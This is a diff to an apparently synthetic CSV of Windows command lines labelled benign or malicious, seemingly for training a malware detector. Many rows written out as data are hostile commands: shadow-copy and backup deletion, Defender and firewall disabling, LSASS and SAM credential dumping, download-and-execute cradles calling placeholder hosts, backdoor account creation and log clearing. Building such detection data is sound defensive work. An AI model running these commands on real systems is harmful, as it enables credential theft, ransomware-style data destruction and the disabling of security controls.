@@ -1,23 +1,30 @@
 log_text,label
 "notepad.exe",0
+"notepad.exe readme.txt",0
 "calculator.exe",0
 "calc.exe",0
 "chrome.exe",0
+"chrome.exe --profile-directory=Default",0
 "firefox.exe",0
 "msedge.exe",0
 "winword.exe splwow64.exe",0
-"excel.exe",0
-"powerpnt.exe",0
+"winword.exe report.docx",0
+"excel.exe budget.xlsx",0
+"powerpnt.exe slides.pptx",0
 "outlook.exe",0
 "explorer.exe",0
 "mspaint.exe",0
 "taskmgr.exe",0
 "code.exe git.exe",0
+"code.exe python.exe",0
 "python.exe app.py",0
+"python.exe -m unittest discover",0
+"python.exe -m pip list",0
 "node.exe npm.exe",0
+"node.exe server.js",0
 "vlc.exe",0
 "spotify.exe",0
-"7z.exe",0
+"7z.exe x archive.zip",0
 "winrar.exe",0
 "cleanmgr.exe",0
 "snippingtool.exe",0
@@ -29,11 +36,13 @@ log_text,label
 "ctfmon.exe sihost.exe",0
 "RuntimeBroker.exe SearchHost.exe",0
 "StartMenuExperienceHost.exe",0
-"cmd.exe dir",0
+"cmd.exe /c dir",0
 "cmd.exe /c echo Hello World",0
+"cmd.exe /c type readme.txt",0
 "powershell.exe Get-Process",0
 "powershell.exe Get-Date",0
 "powershell.exe Get-ChildItem",0
+"powershell.exe Get-Service",0
 "devenv.exe msbuild.exe",0
 "wt.exe powershell.exe",0
 "conhost.exe cmd.exe",0
@@ -48,67 +57,100 @@ log_text,label
 "slack.exe",0
 "discord.exe",0
 "steam.exe",0
-"cmd.exe type readme.txt",0
+"rundll32.exe shell32.dll Control_RunDLL",0
+"rundll32.exe shell32.dll",0
+"ApplicationFrameHost.exe explorer.exe",0
+"msiexec.exe /i installer.msi",0
+"robocopy.exe C:\\docs D:\\backup",0
+"ping.exe 8.8.8.8",0
+"ipconfig.exe /all",0
+"systeminfo.exe",0
+"git.exe status",0
+"docker.exe ps",0
+"VBoxService.exe VBoxTray.exe",0
+"taskhostw.exe audiodg.exe",0
+"reg.exe query HKCU\\Software\\Microsoft",0
+"net.exe view",0
+"schtasks.exe /query",0
+"wevtutil.exe qe System /c:5",0
+"whoami.exe /user",0
 "cmd.exe powershell.exe vssadmin.exe",1
-"cmd.exe vssadmin.exe delete shadows /all /quiet",1
-"vssadmin.exe delete shadows",1
-"vssadmin delete shadows",1
+"cmd.exe /c vssadmin.exe delete shadows /all /quiet",1
+"vssadmin.exe delete shadows /all",1
+"vssadmin.exe resize shadowstorage /for=c:",1
+"wmic.exe shadowcopy delete",1
+"wbadmin.exe delete catalog -quiet",1
+"wbadmin.exe delete systemstatebackup -keepVersions:0",1
+"bcdedit.exe /set {default} recoveryenabled no",1
+"bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures",1
+"ransomware.exe vssadmin.exe taskkill.exe",1
+"cipher.exe /w:C",1
 "svchost.exe regedit.exe taskkill.exe",1
-"wmic.exe powershell.exe net.exe",1
-"certutil.exe bitsadmin.exe",1
-"certutil.exe -urlcache -split -f",1
-"certutil -urlcache",1
-"bitsadmin.exe /transfer",1
-"powershell.exe Invoke-WebRequest",1
-"powershell Invoke-WebRequest",1
-"powershell.exe -ExecutionPolicy Bypass -Command Invoke-WebRequest",1
-"powershell.exe -nop -w hidden -enc",1
-"powershell.exe -enc",1
-"powershell.exe DownloadString",1
-"powershell.exe DownloadFile",1
-"powershell.exe IEX",1
 "taskkill.exe /f /im msmpeng.exe",1
 "taskkill.exe /f /im sqlservr.exe",1
+"taskkill.exe /f /im vssvc.exe",1
 "net.exe stop windefend",1
-"net stop windefend",1
+"net.exe stop wscsvc",1
+"sc.exe config WinDefend start= disabled",1
+"sc.exe create RemoteService binpath= cmd.exe",1
+"powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true",1
+"powershell.exe Add-MpPreference -ExclusionPath C:\\",1
 "reg.exe add HKLM\\Software\\Policies\\Microsoft\\Windows Defender /v DisableAntiSpyware /t REG_DWORD /d 1 /f",1
 "reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater",1
 "reg.exe add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Backdoor",1
-"schtasks.exe /create /sc onlogon /tn Payload",1
-"schtasks.exe /create /tn MaliciousTask",1
-"sc.exe create RemoteService binpath=",1
-"bcdedit.exe /set recoveryenabled no",1
-"bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures",1
-"wbadmin.exe delete catalog -quiet",1
-"wevtutil.exe cl Security",1
-"wevtutil.exe cl System",1
-"mimikatz.exe sekurlsa::logonpasswords",1
-"reg.exe save hklm\\sam sam.save",1
-"rundll32.exe comsvcs.dll MiniDump",1
-"procdump.exe -ma lsass.exe",1
-"mshta.exe vbscript:Close(Execute(CreateObject))",1
-"mshta.exe javascript:",1
-"regsvr32.exe /s /u /i:http:// scrobj.dll",1
-"regsvr32.exe /s /i:",1
-"rundll32.exe shell32.dll",0
-"wmic.exe process call create",1
-"wmic.exe shadowcopy delete",1
-"cmd.exe /c whoami.exe",1
-"cmd.exe /c net.exe user",1
-"net.exe localgroup administrators /add",1
-"net.exe user backdoor Password123! /add",1
-"curl.exe -O http://malicious.ru/payload.exe",1
-"cscript.exe payload.vbs",1
-"wscript.exe malware.js",1
+"reg.exe add HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f",1
+"schtasks.exe /create /sc onlogon /tn Payload /tr cmd.exe",1
+"schtasks.exe /create /tn MaliciousTask /tr powershell.exe",1
+"schtasks.exe /create /sc minute /mo 5 /tn Persistence",1
+"certutil.exe bitsadmin.exe",1
+"certutil.exe -urlcache -split -f http://payload.invalid/a.exe",1
+"cmd.exe /c certutil.exe -urlcache -split -f payload.exe",1
+"bitsadmin.exe /transfer updatejob /download http://payload.invalid/b.exe",1
+"bitsadmin.exe /create /download update",1
+"curl.exe -O http://payload.invalid/stage2.exe",1
+"curl.exe -s http://payload.invalid/dropper.ps1",1
+"powershell.exe Invoke-WebRequest -Uri http://payload.invalid/a.exe",1
+"powershell.exe -ExecutionPolicy Bypass -Command Invoke-WebRequest",1
+"powershell.exe -nop -w hidden -enc SQBFAFgA",1
+"powershell.exe -EncodedCommand ZQBjAGgAbwA=",1
+"powershell.exe IEX (New-Object Net.WebClient).DownloadString",1
+"powershell.exe (New-Object Net.WebClient).DownloadFile",1
 "powershell.exe Start-Process cmd.exe -WindowStyle Hidden",1
-"cipher.exe /w:C",1
-"ransomware.exe vssadmin.exe taskkill.exe",1
+"powershell.exe -ExecutionPolicy Unrestricted -File inject.ps1",1
+"powershell.exe Reflection.Assembly LoadFrom",1
 "dropper.exe certutil.exe cmd.exe powershell.exe",1
 "stealer.exe reg.exe cmd.exe curl.exe",1
 "backdoor.exe nc.exe cmd.exe",1
 "keylogger.exe rundll32.exe",1
-"powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true",1
-"powershell.exe Add-MpPreference -ExclusionPath C:\\",1
-"wmic.exe /node:localhost process call create cmd.exe",1
-"cmd.exe /c certutil.exe -urlcache -split -f http://evil.com/b.exe b.exe & b.exe",1
-"powershell.exe -ExecutionPolicy Unrestricted -File inject.ps1",1
+"mimikatz.exe sekurlsa::logonpasswords",1
+"mimikatz.exe lsadump::sam",1
+"reg.exe save hklm\\sam sam.save",1
+"reg.exe save hklm\\system system.save",1
+"rundll32.exe comsvcs.dll MiniDump 624 lsass.dmp full",1
+"rundll32.exe javascript:\\..\\mshtml,RunHTMLApplication",1
+"procdump.exe -ma lsass.exe lsass.dmp",1
+"procdump.exe -accepteula -ma lsass.exe",1
+"mshta.exe vbscript:Close(Execute(CreateObject))",1
+"mshta.exe javascript:eval(GetObject)",1
+"mshta.exe http://payload.invalid/stage.hta",1
+"regsvr32.exe /s /u /i:http://payload.invalid/file.sct scrobj.dll",1
+"regsvr32.exe /s /n /u /i:http://payload.invalid/backdoor.sct scrobj.dll",1
+"wmic.exe process call create cmd.exe",1
+"wmic.exe /node:localhost process call create powershell.exe",1
+"wmic.exe powershell.exe net.exe",1
+"cscript.exe payload.vbs",1
+"cscript.exe //nologo stage.vbs",1
+"wscript.exe dropper.js",1
+"wscript.exe //b malware.wsf",1
+"cmd.exe /c whoami.exe & net.exe user",1
+"net.exe user backdoor TempPass123! /add",1
+"net.exe localgroup administrators backdoor /add",1
+"wevtutil.exe cl Security",1
+"wevtutil.exe cl System",1
+"wevtutil.exe cl Application",1
+"icacls.exe C:\\Windows\\System32 /grant Administrators:F",1
+"nltest.exe /domain_trusts",1
+"netsh.exe advfirewall set allprofiles state off",1
+"netsh.exe firewall set opmode disable",1
+"cmd.exe /c shutdown.exe /s /t 0",1
+"shutdown.exe /r /f /t 0",1
